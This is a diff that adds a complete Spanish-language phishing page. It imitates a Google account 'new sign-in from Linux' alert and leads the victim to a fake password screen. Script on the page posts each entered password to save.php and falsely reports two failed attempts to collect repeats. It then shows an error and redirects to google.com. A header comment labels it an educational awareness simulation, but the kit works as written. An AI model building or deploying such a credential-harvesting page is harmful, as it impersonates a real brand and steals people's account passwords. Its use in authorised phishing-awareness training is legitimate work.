@@ -1,0 +1,964 @@
+<!--
+  AVISO: Este código forma parte de una simulación educativa de concienciación
+  sobre phishing realizada en un entorno controlado. No debe utilizarse con
+  fines maliciosos ni contra objetivos sin autorización previa explícita.
+-->
+
+
+
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Alerta de Seguridad - Verificación</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: 'Segoe UI', system-ui, -apple-system, Roboto, sans-serif;
+    }
+
+    body {
+      background-color: #ffffff;
+      color: #1f1f1f;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+    }
+
+    /* --- VISTAS --- */
+    #vista-alerta {
+      display: flex;
+      flex-direction: column;
+      min-height: 100vh;
+    }
+
+    #vista-verificacion {
+      display: none;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+      background-color: #f0f4f9;
+      padding: 24px;
+    }
+
+    /* --- HEADER --- */
+    header {
+      padding: 14px 28px;
+      border-bottom: 1px solid #e0e2e0;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+
+    .header-left {
+      font-size: 1.45rem;
+      font-weight: 500;
+      color: #1f1f1f;
+      display: flex;
+      align-items: center;
+      gap: 7px;
+      letter-spacing: -0.2px;
+    }
+
+    .header-left span {
+      color: #5e5e5e;
+      font-weight: 400;
+    }
+
+    .header-right {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+    }
+
+    .icon-btn {
+      width: 40px;
+      height: 40px;
+      border-radius: 50%;
+      background: transparent;
+      border: none;
+      color: #444746;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      transition: background-color 0.2s;
+    }
+
+    .icon-btn:hover {
+      background-color: rgba(0, 0, 0, 0.06);
+    }
+
+    .avatar-ring {
+      width: 38px;
+      height: 38px;
+      border-radius: 50%;
+      padding: 2px;
+      background: linear-gradient(135deg, #4285f4, #a8c7fa, #d3a6f7);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+    }
+
+    .avatar-header {
+      width: 100%;
+      height: 100%;
+      border-radius: 50%;
+      background-color: #d96b00;
+      color: #ffffff;
+      border: 2px solid #ffffff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 0.95rem;
+      font-weight: 500;
+    }
+
+    /* --- VISTA 1: TARJETA DE ALERTA --- */
+    main {
+      flex: 1;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 24px;
+    }
+
+    .card {
+      width: 100%;
+      max-width: 440px;
+      background-color: #ffffff;
+      border: 1px solid #dadce0;
+      border-radius: 16px;
+      padding: 28px;
+    }
+
+    .card-peligro {
+      max-width: 480px;
+      padding: 32px 28px 28px;
+      display: none;
+    }
+
+    .card-peligro h2 {
+      font-size: 1.5rem;
+      font-weight: 400;
+      color: #1f1f1f;
+      margin-bottom: 16px;
+    }
+
+    .card-peligro p {
+      font-size: 0.9rem;
+      color: #444746;
+      line-height: 1.5;
+      margin-bottom: 36px;
+    }
+
+    .botones-peligro {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      gap: 16px;
+    }
+
+    .btn-cancelar {
+      background: transparent;
+      border: none;
+      color: #0b57d0;
+      font-size: 0.9rem;
+      font-weight: 500;
+      padding: 10px 16px;
+      border-radius: 24px;
+      cursor: pointer;
+      transition: background-color 0.2s;
+    }
+
+    .btn-cancelar:hover {
+      background-color: rgba(11, 87, 208, 0.08);
+    }
+
+    .btn-cambiar {
+      background-color: #b3261e;
+      color: #ffffff;
+      border: none;
+      font-size: 0.9rem;
+      font-weight: 500;
+      padding: 11px 24px;
+      border-radius: 24px;
+      cursor: pointer;
+      transition: background-color 0.2s;
+    }
+
+    .btn-cambiar:hover {
+      background-color: #9c211a;
+    }
+
+    .fecha {
+      font-size: 0.85rem;
+      color: #5e5e5e;
+      margin-bottom: 14px;
+    }
+
+    h1 {
+      font-size: 1.45rem;
+      font-weight: 400;
+      margin-bottom: 16px;
+      color: #1f1f1f;
+    }
+
+    .usuario {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 20px;
+      font-size: 0.9rem;
+      color: #1f1f1f;
+    }
+
+    .avatar {
+      width: 24px;
+      height: 24px;
+      background-color: #d97706;
+      color: #ffffff;
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 0.75rem;
+      font-weight: 600;
+    }
+
+    .descripcion {
+      font-size: 0.875rem;
+      color: #444746;
+      margin-bottom: 24px;
+      line-height: 1.4;
+    }
+
+    .dispositivo-info {
+      display: flex;
+      align-items: center;
+      gap: 20px;
+      margin-bottom: 32px;
+    }
+
+    .icono-circulo {
+      width: 84px;
+      height: 84px;
+      background-color: #f0f4f9;
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      flex-shrink: 0;
+    }
+
+    .detalles-texto .so {
+      font-size: 1.05rem;
+      font-weight: 500;
+      color: #1f1f1f;
+      margin-bottom: 4px;
+    }
+
+    .detalles-texto .ubicacion {
+      font-size: 0.9rem;
+      color: #5e5e5e;
+    }
+
+    .pregunta {
+      font-size: 0.95rem;
+      color: #1f1f1f;
+      margin-bottom: 18px;
+    }
+
+    .botones {
+      display: flex;
+      justify-content: space-between;
+      gap: 12px;
+      flex-wrap: wrap;
+    }
+
+    .btn {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      padding: 9px 18px;
+      border-radius: 24px;
+      font-size: 0.875rem;
+      font-weight: 500;
+      cursor: pointer;
+      background: transparent;
+      border: 1px solid #747775;
+      text-decoration: none;
+      transition: background-color 0.2s;
+    }
+
+    .btn-no {
+      color: #b3261e;
+    }
+
+    .btn-no:hover {
+      background-color: rgba(179, 38, 30, 0.08);
+    }
+
+    .btn-si {
+      color: #0b57d0;
+    }
+
+    .btn-si:hover {
+      background-color: rgba(11, 87, 208, 0.08);
+    }
+
+    .mensaje-estado {
+      margin-top: 20px;
+      font-size: 0.85rem;
+      text-align: center;
+      color: #5e5e5e;
+      min-height: 20px;
+    }
+
+    footer {
+      padding: 20px 32px;
+      display: flex;
+      align-items: center;
+      gap: 24px;
+      font-size: 0.8rem;
+    }
+
+    footer a {
+      color: #5e5e5e;
+      text-decoration: none;
+      transition: color 0.2s;
+    }
+
+    footer a:hover {
+      color: #1f1f1f;
+    }
+
+    /* --- VISTA 2: VERIFICACIÓN DE CONTRASEÑA --- */
+    .verify-wrapper {
+      width: 100%;
+      max-width: 960px;
+    }
+
+    .verify-card {
+      background-color: #ffffff;
+      border-radius: 28px;
+      padding: 36px 40px 44px;
+      display: flex;
+      justify-content: space-between;
+      gap: 48px;
+    }
+
+    .verify-left {
+      flex: 1;
+      display: flex;
+      flex-direction: column;
+      align-items: flex-start;
+    }
+
+    .google-g-icon {
+      width: 48px;
+      height: 48px;
+      margin-bottom: 24px;
+    }
+
+    .verify-name {
+      font-size: 2.5rem;
+      font-weight: 400;
+      color: #1f1f1f;
+      margin-bottom: 20px;
+      letter-spacing: -0.5px;
+    }
+
+    .account-pill {
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      border: 1px solid #747775;
+      border-radius: 100px;
+      padding: 4px 12px 4px 6px;
+      background: transparent;
+      color: #1f1f1f;
+      font-size: 0.9rem;
+      font-weight: 500;
+      cursor: pointer;
+    }
+
+    .pill-avatar {
+      width: 24px;
+      height: 24px;
+      border-radius: 50%;
+      background-color: #d96b00;
+      color: #ffffff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 0.8rem;
+      font-weight: 500;
+    }
+
+    .pill-arrow {
+      margin-left: 2px;
+      color: #1f1f1f;
+    }
+
+    .verify-right {
+      flex: 1;
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+      padding-top: 72px;
+    }
+
+    .verify-instruction {
+      font-size: 0.95rem;
+      color: #1f1f1f;
+      margin-bottom: 36px;
+    }
+
+    .input-group {
+      margin-top: 20px;
+      margin-bottom: 10px;
+    }
+
+    .input-wrapper {
+      position: relative;
+    }
+
+    .password-input {
+      width: 100%;
+      background-color: transparent;
+      border: 1px solid #747775;
+      border-radius: 4px;
+      padding: 16px 14px;
+      color: #1f1f1f;
+      font-size: 1rem;
+      outline: none;
+      transition: border-color 0.2s;
+    }
+
+    .password-input:focus {
+      border-color: #0b57d0;
+      border-width: 2px;
+      padding: 15px 13px;
+    }
+
+    .floating-label {
+      position: absolute;
+      top: 50%;
+      left: 10px;
+      transform: translateY(-50%);
+      font-size: 16px;
+      color: #777;
+      pointer-events: none;
+      background-color: #ffffff;
+      padding: 0 5px;
+      z-index: 2;
+      transition: all 0.2s ease;
+    }
+
+    .password-input:focus + .floating-label,
+    .password-input:not(:placeholder-shown) + .floating-label {
+      top: 0;
+      left: 8px;
+      font-size: 12px;
+      color: #0b57d0;
+    }
+
+    .input-wrapper.has-error .password-input,
+    .input-wrapper.has-error .password-input:focus {
+      border-color: #b3261e;
+      border-width: 1px;
+      padding: 16px 14px;
+    }
+
+    .input-wrapper.has-error .floating-label,
+    .input-wrapper.has-error .password-input:focus + .floating-label,
+    .input-wrapper.has-error .password-input:not(:placeholder-shown) + .floating-label {
+      color: #b3261e;
+    }
+
+    .error-message {
+      display: none;
+      align-items: flex-start;
+      gap: 8px;
+      color: #b3261e;
+      font-size: 0.78rem;
+      line-height: 1.4;
+      margin-top: 8px;
+      margin-bottom: 14px;
+    }
+
+    .error-message svg {
+      flex-shrink: 0;
+      margin-top: 1px;
+    }
+
+    .show-password-row {
+      display: flex;
+      align-items: center;
+      gap: 16px;
+      margin-top: 14px;
+      margin-bottom: 48px;
+      cursor: pointer;
+      user-select: none;
+    }
+
+    .show-password-row input[type="checkbox"] {
+      appearance: none;
+      -webkit-appearance: none;
+      width: 18px;
+      height: 18px;
+      border: 2px solid #444746;
+      border-radius: 2px;
+      background-color: transparent;
+      cursor: pointer;
+      display: grid;
+      place-content: center;
+    }
+
+    .show-password-row input[type="checkbox"]:checked {
+      background-color: #0b57d0;
+      border-color: #0b57d0;
+    }
+
+    .show-password-row input[type="checkbox"]:checked::before {
+      content: "";
+      width: 10px;
+      height: 10px;
+      clip-path: polygon(14% 44%, 0 65%, 50% 100%, 100% 16%, 80% 0%, 43% 62%);
+      background-color: #ffffff;
+    }
+
+    .show-password-row span {
+      font-size: 0.9rem;
+      color: #1f1f1f;
+    }
+
+    .verify-actions {
+      display: flex;
+      justify-content: flex-end;
+      align-items: center;
+      gap: 24px;
+    }
+
+    .btn-siguiente {
+      background-color: #0b57d0;
+      color: #ffffff;
+      border: none;
+      font-size: 0.9rem;
+      font-weight: 500;
+      padding: 10px 24px;
+      border-radius: 20px;
+      cursor: pointer;
+      transition: background-color 0.2s;
+    }
+
+    .btn-siguiente:hover {
+      background-color: #0842a0;
+    }
+
+    .verify-footer {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      padding: 20px 12px 0;
+      font-size: 0.8rem;
+      color: #444746;
+    }
+
+    .lang-selector {
+      display: flex;
+      align-items: center;
+      gap: 24px;
+      cursor: pointer;
+    }
+
+    .verify-footer-links {
+      display: flex;
+      gap: 28px;
+    }
+
+    .verify-footer-links a {
+      color: #444746;
+      text-decoration: none;
+    }
+
+    .verify-footer-links a:hover {
+      color: #1f1f1f;
+    }
+
+    /* --- MODAL DE ERROR --- */
+    .google-modal-overlay {
+      position: fixed;
+      inset: 0;
+      background-color: rgba(32, 33, 36, 0.6);
+      display: none;
+      justify-content: center;
+      align-items: center;
+      z-index: 1000;
+    }
+
+    .google-modal-overlay.is-open {
+      display: flex;
+      animation: fadeIn 0.2s ease-out;
+    }
+
+    .google-modal-box {
+      background-color: #ffffff;
+      width: 90%;
+      max-width: 360px;
+      border-radius: 28px;
+      padding: 24px;
+      box-shadow: 0 11px 15px -7px rgba(0, 0, 0, 0.2),
+                  0 24px 38px 3px rgba(0, 0, 0, 0.14),
+                  0 9px 46px 8px rgba(0, 0, 0, 0.12);
+      text-align: center;
+      animation: scaleIn 0.2s cubic-bezier(0.2, 0, 0, 1);
+    }
+
+    .google-modal-icon {
+      width: 40px;
+      height: 40px;
+      border-radius: 50%;
+      background-color: #fce8e6;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      margin-bottom: 16px;
+    }
+
+    .google-modal-title {
+      margin: 0 0 12px;
+      font-size: 20px;
+      font-weight: 500;
+      color: #1f1f1f;
+      letter-spacing: -0.2px;
+    }
+
+    .google-modal-text {
+      margin: 0 0 24px;
+      font-size: 14px;
+      line-height: 1.5;
+      color: #444746;
+    }
+
+    .google-modal-actions {
+      display: flex;
+      justify-content: flex-end;
+    }
+
+    .google-btn-primary {
+      background-color: #0b57d0;
+      color: #ffffff;
+      border: none;
+      border-radius: 20px;
+      padding: 10px 24px;
+      font-size: 14px;
+      font-weight: 500;
+      cursor: pointer;
+      transition: background-color 0.2s, box-shadow 0.2s;
+    }
+
+    .google-btn-primary:hover {
+      background-color: #0842a0;
+      box-shadow: 0 1px 2px rgba(0, 0, 0, 0.3);
+    }
+
+    @keyframes fadeIn {
+      from { opacity: 0; }
+      to { opacity: 1; }
+    }
+
+    @keyframes scaleIn {
+      from { transform: scale(0.92); opacity: 0; }
+      to { transform: scale(1); opacity: 1; }
+    }
+
+    @media (max-width: 768px) {
+      .verify-card {
+        flex-direction: column;
+        padding: 28px 24px;
+        gap: 24px;
+      }
+      .verify-right {
+        padding-top: 12px;
+      }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- VISTA 1: ALERTA DE SEGURIDAD -->
+  <div id="vista-alerta">
+    <header>
+      <div class="header-left">
+        Google <span>Cuenta</span>
+      </div>
+
+      <div class="header-right">
+        <button class="icon-btn" title="Ayuda" onclick="alert('Sección de ayuda')">
+          <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+            <circle cx="12" cy="12" r="10"></circle>
+            <path d="M9.09 9a3 3 0 0 1 5.83 1c0 2-3 3-3 3"></path>
+            <line x1="12" y1="17" x2="12.01" y2="17"></line>
+          </svg>
+        </button>
+
+        <button class="icon-btn" title="Aplicaciones" onclick="alert('Menú de aplicaciones')">
+          <svg width="22" height="22" viewBox="0 0 24 24" fill="currentColor">
+            <circle cx="5" cy="5" r="2"></circle>
+            <circle cx="12" cy="5" r="2"></circle>
+            <circle cx="19" cy="5" r="2"></circle>
+            <circle cx="5" cy="12" r="2"></circle>
+            <circle cx="12" cy="12" r="2"></circle>
+            <circle cx="19" cy="12" r="2"></circle>
+            <circle cx="5" cy="19" r="2"></circle>
+            <circle cx="12" cy="19" r="2"></circle>
+            <circle cx="19" cy="19" r="2"></circle>
+          </svg>
+        </button>
+
+        <div class="avatar-ring" title="Cuenta de usuario">
+          <div class="avatar-header">U</div>
+        </div>
+      </div>
+    </header>
+
+    <main>
+      <div id="tarjeta-principal" class="card">
+        <div class="fecha">27 de diciembre, 18:55</div>
+        <h1>Nuevo inicio de sesión en Linux</h1>
+
+        <div class="usuario">
+          <div class="avatar">U</div>
+          <span>usuario@ejemplo.com</span>
+        </div>
+
+        <p class="descripcion">Si no has sido tú, tu cuenta está en peligro</p>
+
+        <div class="dispositivo-info">
+          <div class="icono-circulo">
+            <svg width="40" height="40" viewBox="0 0 24 24" fill="none" stroke="#444746" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round">
+              <rect x="2" y="3" width="20" height="14" rx="2" ry="2"></rect>
+              <line x1="2" y1="20" x2="22" y2="20"></line>
+            </svg>
+          </div>
+          <div class="detalles-texto">
+            <div class="so">Linux</div>
+            <div class="ubicacion">Brasil</div>
+          </div>
+        </div>
+
+        <p class="pregunta">¿Reconoces esta actividad?</p>
+
+        <div class="botones">
+          <button class="btn btn-si" onclick="mostrarPeligro()">
+            ✓ Sí, he sido yo
+          </button>
+          <button class="btn btn-no" onclick="mostrarPeligro()">
+            ✕ No, proteger la cuenta
+          </button>
+        </div>
+
+        <div id="estado" class="mensaje-estado"></div>
+      </div>
+
+      <div id="tarjeta-peligro" class="card card-peligro">
+        <h2>Tu cuenta podría estar en peligro</h2>
+        <p>Si no has sido tú, alguien más está usando tu contraseña para acceder a tu cuenta de Google. Deberías cambiar la contraseña de inmediato.</p>
+
+        <div class="botones-peligro">
+          <button class="btn-cancelar" onclick="volverAtras()">Cancelar</button>
+          <button class="btn-cambiar" onclick="irAVerificacion()">Cambiar contraseña</button>
+        </div>
+      </div>
+    </main>
+
+    <footer>
+      <a href="#">Privacidad</a>
+      <a href="#">Términos</a>
+      <a href="#">Ayuda</a>
+      <a href="#">Información</a>
+    </footer>
+  </div>
+
+  <!-- VISTA 2: VERIFICACIÓN DE CONTRASEÑA -->
+  <div id="vista-verificacion">
+    <div class="verify-wrapper">
+      <div class="verify-card">
+        <div class="verify-left">
+          <svg class="google-g-icon" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+            <path d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z" fill="#4285F4"/>
+            <path d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z" fill="#34A853"/>
+            <path d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z" fill="#FBBC05"/>
+            <path d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z" fill="#EA4335"/>
+          </svg>
+
+          <h2 class="verify-name">Le damos la bienvenida</h2>
+
+          <div class="account-pill">
+            <div class="pill-avatar">U</div>
+            <span>usuario@ejemplo.com</span>
+            <svg class="pill-arrow" width="16" height="16" viewBox="0 0 24 24" fill="currentColor">
+              <path d="M7 10l5 5 5-5z"/>
+            </svg>
+          </div>
+        </div>
+
+        <div class="verify-right">
+          <div>
+            <p class="verify-instruction">Debes verificar que eres tú para poder continuar</p>
+
+            <div class="input-group">
+              <div class="input-wrapper">
+                <input type="password" id="input-password" class="password-input" placeholder=" ">
+                <label for="input-password" class="floating-label">Introduce tu contraseña</label>
+              </div>
+
+              <div id="mensaje-error" class="error-message">
+                <svg width="16" height="16" viewBox="0 0 24 24" fill="#b3261e">
+                  <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/>
+                </svg>
+                <span>La contraseña no es correcta. Inténtalo de nuevo.</span>
+              </div>
+            </div>
+
+            <label class="show-password-row">
+              <input type="checkbox" id="check-mostrar" onchange="togglePassword()">
+              <span>Mostrar contraseña</span>
+            </label>
+          </div>
+
+          <div class="verify-actions">
+            <button class="btn-siguiente" onclick="enviarPassword()">Siguiente</button>
+          </div>
+        </div>
+      </div>
+
+      <div class="verify-footer">
+        <div class="lang-selector">
+          <span>Español (España)</span>
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="currentColor">
+            <path d="M7 10l5 5 5-5z"/>
+          </svg>
+        </div>
+
+        <div class="verify-footer-links">
+          <a href="#">Ayuda</a>
+          <a href="#">Privacidad</a>
+          <a href="#">Términos</a>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- MODAL DE ERROR -->
+  <div id="modalError" class="google-modal-overlay" aria-hidden="true">
+    <div class="google-modal-box" role="dialog" aria-labelledby="modalTitle">
+      <div class="google-modal-icon">
+        <svg viewBox="0 0 24 24" width="24" height="24" fill="#d93025">
+          <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/>
+        </svg>
+      </div>
+      <h2 id="modalTitle" class="google-modal-title">Se ha producido un error</h2>
+      <p class="google-modal-text">
+        No se ha podido completar la acción. Inténtalo de nuevo más tarde.
+      </p>
+      <div class="google-modal-actions">
+        <button type="button" class="google-btn-primary" onclick="cerrarModalError()">Entendido</button>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    let intentosFallidos = 0;
+    let timeoutRedireccion = null;
+
+    function mostrarPeligro() {
+      document.getElementById('tarjeta-principal').style.display = 'none';
+      document.getElementById('tarjeta-peligro').style.display = 'block';
+    }
+
+    function volverAtras() {
+      document.getElementById('tarjeta-peligro').style.display = 'none';
+      document.getElementById('tarjeta-principal').style.display = 'block';
+    }
+
+    function irAVerificacion() {
+      document.getElementById('vista-alerta').style.display = 'none';
+      document.getElementById('vista-verificacion').style.display = 'flex';
+    }
+
+    function togglePassword() {
+      const input = document.getElementById('input-password');
+      const checkbox = document.getElementById('check-mostrar');
+      input.type = checkbox.checked ? 'text' : 'password';
+    }
+
+    async function enviarPassword() {
+      const input = document.getElementById('input-password');
+      const errorDiv = document.getElementById('mensaje-error');
+      const wrapper = document.querySelector('.input-wrapper');
+      const valor = input ? input.value.trim() : '';
+
+      if (valor === '') {
+        alert('Introduce tu contraseña para continuar.');
+        return;
+      }
+
+      const formData = new FormData();
+      formData.append('texto', valor);
+
+      try {
+        await fetch('save.php', {
+          method: 'POST',
+          body: formData
+        });
+      } catch (err) {
+        console.error('Error al conectar con save.php:', err);
+      }
+
+      if (intentosFallidos < 2) {
+        intentosFallidos++;
+        wrapper?.classList.add('has-error');
+        errorDiv.style.display = 'flex';
+        input.value = '';
+        input.focus();
+      } else {
+        wrapper?.classList.remove('has-error');
+        errorDiv.style.display = 'none';
+        abrirModalError();
+      }
+    }
+
+    function abrirModalError() {
+      const modal = document.getElementById('modalError');
+      modal.classList.add('is-open');
+      modal.setAttribute('aria-hidden', 'false');
+
+      timeoutRedireccion = setTimeout(() => {
+        window.location.href = 'https://www.google.com';
+      }, 3000);
+    }
+
+    function cerrarModalError() {
+      const modal = document.getElementById('modalError');
+      modal.classList.remove('is-open');
+      modal.setAttribute('aria-hidden', 'true');
+      clearTimeout(timeoutRedireccion);
+    }
+
+    document.getElementById('modalError').addEventListener('click', function (e) {
+      if (e.target === this) cerrarModalError();
+    });
+  </script>
+
+</body>
+</html>
+```[cite: 1]
